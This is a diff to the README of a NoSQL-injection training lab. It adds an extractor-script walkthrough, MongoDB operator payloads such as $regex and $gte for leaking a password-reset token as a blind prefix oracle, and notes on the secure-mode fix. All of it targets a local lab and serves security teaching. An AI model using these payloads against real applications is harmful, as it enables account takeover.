@@ -198,6 +198,30 @@ The application always returns the same generic message:
 
 The token is stored in MongoDB but is never displayed, returned, or logged.
 
+In a real deployment, the user would receive an email like this:
+
+```text
+From: Meridian Security <security@meridian.io>
+To: alex.mercer@meridian.io
+Subject: Reset your Meridian password
+
+Hi Alex,
+
+We received a request to reset the password for your Meridian account.
+Use the link below within 15 minutes:
+
+http://localhost:8081/reset-password?token=<32-character-lowercase-hex-token>
+
+If you did not request this, you can safely ignore this email.
+
+— The Meridian Security Team
+```
+
+The lab simulates email delivery: it does not send this message, and it does
+not print or return the token. The email is shown here only to explain where
+the `/reset-password?token=...` link comes from. To solve the lab, recover the
+token through the oracle.
+
 ### Step 4: Confirm the oracle
 
 The reset page calls:
@@ -271,6 +295,32 @@ for _ in range(32):
         break
 ```
 
+A minimal standalone extractor is included as `script.py`. It is intentionally
+small and focused only on the oracle loop. It does not perform the full
+takeover, and it is hardcoded to `http://localhost:8081`. It assumes a reset has
+already been requested:
+
+```bash
+curl -s -X POST http://localhost:8081/forgot-password \
+  -d 'email=alex.mercer@meridian.io'
+
+python labs/13-nosql-injection/nosql-02-reset-token-oracle/script.py
+```
+
+Expected output:
+
+```text
+[+] Match: '8'  (added '8')
+[+] Match: '80'  (added '0')
+...
+[+] Final token: '80af88832b430248e6f2548e244d54ac'
+```
+
+The token expires after 15 minutes. If `script.py` reports that no character
+extended the prefix, confirm that the lab is in `MODE=vulnerable`, that a reset
+was requested, and that the token has not expired. For a configurable URL or
+Basic Auth, use `exploit.py` instead.
+
 ### Step 6: Reset and take over the account
 
 With the recovered token, submit the reset form:
@@ -289,6 +339,107 @@ Expected secrets:
 
 - **API Key**: `sk_live_meridian_5e8b1d4c7a2f9e6b`
 - **Flag**: `FLAG{nosql_r3s3t_t0k3n_0r4cl3}`
+
+---
+
+## 🔬 Operator Deep Dive: Which MongoDB Operators Work?
+
+The vulnerable handler builds this query:
+
+```js
+const user = await users.findOne({
+  resetToken: token,
+  resetTokenExpiresAt: { $gt: new Date() },
+});
+```
+
+The attacker controls only the **value** of `resetToken`, not the query object.
+That shape determines which operators are reachable and which are useful.
+
+| Payload | Question it asks | Useful for this lab? |
+|---|---|---|
+| `{"$regex":"^a"}` | Does a token start with `a`? | ✅ Yes — prefix extraction |
+| `{"$regex":"^(0|1|2|3)"}` | Is the next character in this set? | ✅ Yes — group testing |
+| `{"$gte":"8"}` | Is the token lexicographically ≥ `8`? | ✅ Yes — binary search |
+| `{"$in":["<full-token>"]}` | Does the whole token equal one of these? | ⚠️ Exact-match only |
+| `{"$ne":"x"}` | Is the token not `x`? | ⚠️ Existence/verification only |
+| `{"$exists":true}` | Does an active token exist? | ⚠️ Existence only |
+| `{"$type":"string"}` | Is the token a string? | ⚠️ Type check only |
+| `{"$not":{"$regex":"^a"}}` | Does the token not start with `a`? | ⚠️ Inverse oracle, no gain |
+| `{"$mod":[2,0]}` | Numeric modulo | ❌ Token is a string |
+| `{"$size":32}` | Array length | ❌ Token is a string |
+| `{"$all":[...]}` | Array contains all values | ❌ Token is a string |
+| `{"$where":"..."}` | Server-side JavaScript | ❌ Top-level only |
+| `{"$expr":{...}}` | Aggregation expression | ❌ Top-level only |
+| `{"$or":[...]}` | Top-level OR | ❌ Top-level only |
+| `{"$text":{...}}` | Text search | ❌ Top-level only |
+
+### Why `$in` is not the right tool
+
+`$in` checks whether the **entire field value** equals one of the listed values.
+It is not a prefix or substring operator. This payload:
+
+```json
+{"token":{"$in":["a","b","c"]}}
+```
+
+asks “is the whole token exactly `a`, `b`, or `c`?” — not “does it start with
+`a`, `b`, or `c`?”
+
+The lab token is 32 lowercase hex characters:
+
+```text
+16^32 = 2^128 ≈ 3.4 × 10^38
+```
+
+Even with a few thousand candidates per request (Express's default JSON body
+limit is 100 KB), exact brute force is infeasible. `$in` becomes interesting
+for short OTPs, invite codes, and coupon codes, where the search space is small.
+
+### `$in` with regex is rejected
+
+MongoDB does not allow `$regex` operator expressions inside `$in`:
+
+```json
+{"token":{"$in":[{"$regex":"^a"},{"$regex":"^b"}]}}
+```
+
+It errors, and the vulnerable handler's catch block returns `404`. MongoDB does
+support regex literals inside `$in` (`/^a/`), but a JSON body cannot express a
+BSON regex literal, and this app uses `express.json()`. The field-level
+equivalent is `$regex` alternation:
+
+```json
+{"token":{"$regex":"^(a|b|c)"}}
+```
+
+### Top-level operators are not reachable
+
+`$where`, `$expr`, `$text`, `$or`, `$and`, `$nor`, `$jsonSchema`, and `$comment`
+must be siblings of `resetToken` in the query object. The handler builds that
+object itself; the attacker only supplies the value of `resetToken`. So these
+operators never reach the query.
+
+If the handler had spread the request body into the query, e.g.
+`findOne({ ...req.body })`, then `$where`/`$expr` would be reachable and the lab
+would be a different, more severe bug.
+
+### Request-count comparison
+
+| Strategy | Requests for a 32-character hex token |
+|---|---|
+| Linear `$regex` prefix scan | 512 worst case, ~272 average |
+| `$regex` group testing | 128 |
+| `$gte` binary search | 128 |
+| `$in` exact brute force | Infeasible (`2^128` space) |
+
+In practice, the linear `$regex` scan is the most reliable choice when several
+users may have active reset tokens, because it follows one token's exact
+prefix. Group testing and `$gte` binary search are faster but can become
+ambiguous if multiple tokens are active.
+
+In secure mode, every operator payload above is an object, so it is rejected
+with `400` before MongoDB. The hashed lookup also removes the prefix oracle.
 
 ---
 
@@ -455,6 +606,7 @@ from the public web app.
 labs/13-nosql-injection/nosql-02-reset-token-oracle/
 ├── README.md
 ├── exploit.py
+├── script.py
 ├── docker-compose.lab.yml
 └── app/
     ├── Dockerfile
@@ -478,6 +630,8 @@ labs/13-nosql-injection/nosql-02-reset-token-oracle/
   through without type validation
 - How a `200`/`404` difference becomes a blind prefix oracle
 - Why high-entropy tokens are not enough when an endpoint can test guesses
+- How the query shape determines which MongoDB operators are reachable, and
+  why `$in` is an exact-match operator rather than a prefix oracle
 - How to chain a token leak into a full account takeover
 - Why hashing reset tokens at rest limits the impact of a database leak
 - Why a safe login does not make the rest of an application safe
